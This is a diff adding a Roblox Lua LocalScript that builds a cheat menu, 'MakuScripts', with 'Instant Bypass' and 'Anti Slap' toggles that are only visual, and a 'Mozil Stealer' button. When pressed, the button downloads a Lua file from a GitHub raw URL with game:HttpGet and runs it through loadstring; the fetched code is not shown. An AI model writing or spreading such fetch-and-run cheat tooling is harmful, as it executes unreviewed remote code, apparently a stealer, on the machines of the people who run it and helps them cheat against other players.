@@ -1,0 +1,270 @@
+-- MakuScripts UI (Galaxy Border Edition) + Mozil Stealer loadstring
+-- Red, draggable, Instant Bypass + Anti Slap + Mozil Stealer (executes provided loadstring)
+-- Place as a LocalScript. Prefers CoreGui, falls back to PlayerGui.
+
+local Players = game:GetService("Players")
+local TweenService = game:GetService("TweenService")
+local task = task
+
+local player = Players.LocalPlayer
+local parentGui = nil
+local ok, cg = pcall(function() return game:GetService("CoreGui") end)
+if ok and cg then
+    parentGui = cg
+else
+    parentGui = player:WaitForChild("PlayerGui")
+end
+
+-- Remove old GUI if present
+if parentGui:FindFirstChild("MakuScriptsUI") then
+    parentGui.MakuScriptsUI:Destroy()
+end
+
+local screenGui = Instance.new("ScreenGui")
+screenGui.Name = "MakuScriptsUI"
+screenGui.ResetOnSpawn = false
+screenGui.Parent = parentGui
+
+-- Main Frame
+local main = Instance.new("Frame")
+main.Name = "MainFrame"
+main.Size = UDim2.new(0, 220, 0, 150)
+main.Position = UDim2.new(0.62, 0, 0.12, 0)
+main.BackgroundColor3 = Color3.fromRGB(28, 6, 6)
+main.BorderSizePixel = 0
+main.Active = true
+main.Draggable = true -- enables dragging on PC & mobile
+main.Parent = screenGui
+
+local mainCorner = Instance.new("UICorner")
+mainCorner.CornerRadius = UDim.new(0, 14)
+mainCorner.Parent = main
+
+-- HD Galaxy Border Effect
+local stroke = Instance.new("UIStroke")
+stroke.Thickness = 3
+stroke.Transparency = 0
+stroke.ApplyStrokeMode = Enum.ApplyStrokeMode.Border
+stroke.Parent = main
+
+local gradient = Instance.new("UIGradient")
+gradient.Color = ColorSequence.new({
+    ColorSequenceKeypoint.new(0, Color3.fromRGB(170, 0, 255)), -- purple
+    ColorSequenceKeypoint.new(0.33, Color3.fromRGB(0, 120, 255)), -- blue
+    ColorSequenceKeypoint.new(0.66, Color3.fromRGB(255, 0, 170)), -- pink
+    ColorSequenceKeypoint.new(1, Color3.fromRGB(0, 255, 255)) -- cyan
+})
+gradient.Rotation = 45
+gradient.Parent = stroke
+
+-- Animate galaxy border
+task.spawn(function()
+    while task.wait(0.05) do
+        if not gradient.Parent then break end
+        gradient.Rotation = (gradient.Rotation + 2) % 360
+    end
+end)
+
+-- Title
+local title = Instance.new("TextLabel")
+title.Size = UDim2.new(1, -16, 0, 30)
+title.Position = UDim2.new(0, 8, 0, 6)
+title.BackgroundTransparency = 1
+title.Font = Enum.Font.GothamBold
+title.TextSize = 20
+title.Text = "MakuScripts"
+title.TextColor3 = Color3.fromRGB(255, 110, 110)
+title.TextXAlignment = Enum.TextXAlignment.Left
+title.Parent = main
+
+-- Instant Bypass big button
+local instantBg = Instance.new("Frame")
+instantBg.Size = UDim2.new(1, -16, 0, 44)
+instantBg.Position = UDim2.new(0, 8, 0, 36)
+instantBg.BackgroundColor3 = Color3.fromRGB(55, 7, 7)
+instantBg.Parent = main
+
+local instantCorner = Instance.new("UICorner")
+instantCorner.CornerRadius = UDim.new(0, 12)
+instantCorner.Parent = instantBg
+
+local instantBtn = Instance.new("TextButton")
+instantBtn.Size = UDim2.new(1, 0, 1, 0)
+instantBtn.BackgroundTransparency = 1
+instantBtn.Font = Enum.Font.GothamBold
+instantBtn.Text = "Instant Bypass"
+instantBtn.TextSize = 18
+instantBtn.TextColor3 = Color3.fromRGB(220, 80, 80)
+instantBtn.Parent = instantBg
+
+-- Status label
+local statusLabel = Instance.new("TextLabel")
+statusLabel.Size = UDim2.new(1, -16, 0, 18)
+statusLabel.Position = UDim2.new(0, 8, 0, 86)
+statusLabel.BackgroundTransparency = 1
+statusLabel.Font = Enum.Font.Gotham
+statusLabel.TextSize = 14
+statusLabel.Text = "Status: OFF"
+statusLabel.TextColor3 = Color3.fromRGB(220, 120, 120)
+statusLabel.TextXAlignment = Enum.TextXAlignment.Left
+statusLabel.Parent = main
+
+-- Bottom container
+local bottom = Instance.new("Frame")
+bottom.Size = UDim2.new(1, -16, 0, 40)
+bottom.Position = UDim2.new(0, 8, 0, 108)
+bottom.BackgroundTransparency = 1
+bottom.Parent = main
+
+-- Anti Slap
+local antiFrame = Instance.new("Frame")
+antiFrame.Size = UDim2.new(0.48, 0, 1, 0)
+antiFrame.BackgroundColor3 = Color3.fromRGB(55, 7, 7)
+antiFrame.Parent = bottom
+
+local antiCorner = Instance.new("UICorner")
+antiCorner.CornerRadius = UDim.new(0, 10)
+antiCorner.Parent = antiFrame
+
+local antiBtn = Instance.new("TextButton")
+antiBtn.Size = UDim2.new(1, 0, 1, 0)
+antiBtn.BackgroundTransparency = 1
+antiBtn.Font = Enum.Font.GothamBold
+antiBtn.Text = "Anti Slap"
+antiBtn.TextSize = 15
+antiBtn.TextColor3 = Color3.fromRGB(220, 80, 80)
+antiBtn.Parent = antiFrame
+
+-- Mozil Stealer placeholder (will execute provided loadstring)
+local mozilFrame = Instance.new("Frame")
+mozilFrame.Size = UDim2.new(0.48, 0, 1, 0)
+mozilFrame.Position = UDim2.new(0.52, 0, 0, 0)
+mozilFrame.BackgroundColor3 = Color3.fromRGB(45, 6, 6)
+mozilFrame.Parent = bottom
+
+local mozilCorner = Instance.new("UICorner")
+mozilCorner.CornerRadius = UDim.new(0, 10)
+mozilCorner.Parent = mozilFrame
+
+local mozilBtn = Instance.new("TextButton")
+mozilBtn.Size = UDim2.new(1, 0, 1, 0)
+mozilBtn.BackgroundTransparency = 1
+mozilBtn.Font = Enum.Font.GothamBold
+mozilBtn.Text = "Mozil Stealer"
+mozilBtn.TextSize = 15
+mozilBtn.TextColor3 = Color3.fromRGB(240, 200, 200)
+mozilBtn.Parent = mozilFrame
+
+-- tiny notify label (for feedback)
+local notify = Instance.new("TextLabel")
+notify.Size = UDim2.new(1, -16, 0, 16)
+notify.Position = UDim2.new(0, 8, 1, -20)
+notify.BackgroundTransparency = 1
+notify.Font = Enum.Font.Gotham
+notify.TextSize = 13
+notify.Text = ""
+notify.TextColor3 = Color3.fromRGB(200,200,200)
+notify.TextXAlignment = Enum.TextXAlignment.Center
+notify.Parent = main
+
+-- State
+local instantOn = false
+local antiOn = false
+
+-- Helper: show brief notify
+local function flashNotify(text, color, dur)
+    notify.Text = text or ""
+    if color then notify.TextColor3 = color end
+    delay(dur or 2, function()
+        if notify and notify.Parent then
+            notify.Text = ""
+        end
+    end)
+end
+
+-- Toggle visuals helpers
+local function setInstant(on)
+    instantOn = on
+    if on then
+        instantBtn.TextColor3 = Color3.fromRGB(20,200,40)
+        statusLabel.Text = "Status: ON"
+        statusLabel.TextColor3 = Color3.fromRGB(120,255,120)
+        pcall(function()
+            TweenService:Create(instantBg, TweenInfo.new(0.09), {BackgroundColor3 = Color3.fromRGB(28,80,28)}):Play()
+        end)
+    else
+        instantBtn.TextColor3 = Color3.fromRGB(220,80,80)
+        statusLabel.Text = "Status: OFF"
+        statusLabel.TextColor3 = Color3.fromRGB(220,120,120)
+        pcall(function()
+            TweenService:Create(instantBg, TweenInfo.new(0.09), {BackgroundColor3 = Color3.fromRGB(55,7,7)}):Play()
+        end)
+    end
+end
+
+local function setAnti(on)
+    antiOn = on
+    if on then
+        antiBtn.TextColor3 = Color3.fromRGB(20,200,40)
+        pcall(function()
+            TweenService:Create(antiFrame, TweenInfo.new(0.09), {BackgroundColor3 = Color3.fromRGB(28,80,28)}):Play()
+        end)
+    else
+        antiBtn.TextColor3 = Color3.fromRGB(220,80,80)
+        pcall(function()
+            TweenService:Create(antiFrame, TweenInfo.new(0.09), {BackgroundColor3 = Color3.fromRGB(55,7,7)}):Play()
+        end)
+    end
+end
+
+-- Button events
+instantBtn.MouseButton1Click:Connect(function()
+    setInstant(not instantOn)
+    -- place enable/disable logic for Instant Bypass here if needed
+end)
+
+antiBtn.MouseButton1Click:Connect(function()
+    setAnti(not antiOn)
+    -- place enable/disable logic for Anti Slap here if needed
+end)
+
+-- Mozil loadstring provided by user:
+local MOZIL_LOADSTRING = [[loadstring(game:HttpGet("https://raw.githubusercontent.com/MoziIOnTop/MoziIHub/refs/heads/main/5f02e43870b330ba.lua.txt"))()]]
+
+mozilBtn.MouseButton1Click:Connect(function()
+    flashNotify("Running Mozil Stealer...", Color3.fromRGB(255, 210, 120), 2)
+    local ok, err = pcall(function()
+        local f = loadstring(MOZIL_LOADSTRING)
+        if type(f) ~= "function" then error("loadstring did not return a function") end
+        f()
+    end)
+    if ok then
+        flashNotify("Mozil executed successfully.", Color3.fromRGB(120,255,120), 2)
+    else
+        flashNotify("Mozil error: "..tostring(err), Color3.fromRGB(255,100,100), 4)
+    end
+end)
+
+-- Init states
+setInstant(false)
+setAnti(false)
+
+-- Entrance animation
+do
+    local start = UDim2.new(main.Position.X.Scale, main.Position.X.Offset, -0.3, 0)
+    main.Position = start
+    pcall(function()
+        TweenService:Create(main, TweenInfo.new(0.45, Enum.EasingStyle.Back, Enum.EasingDirection.Out), {Position = UDim2.new(0.62, 0, 0.12, 0)}):Play()
+    end)
+end
+
+-- Optional attributes for external scripts
+screenGui:SetAttribute("InstantOn", instantOn)
+screenGui:SetAttribute("AntiOn", antiOn)
+
+instantBtn:GetPropertyChangedSignal("TextColor3"):Connect(function()
+    screenGui:SetAttribute("InstantOn", instantOn)
+end)
+antiBtn:GetPropertyChangedSignal("TextColor3"):Connect(function()
+    screenGui:SetAttribute("AntiOn", antiOn)
+end)
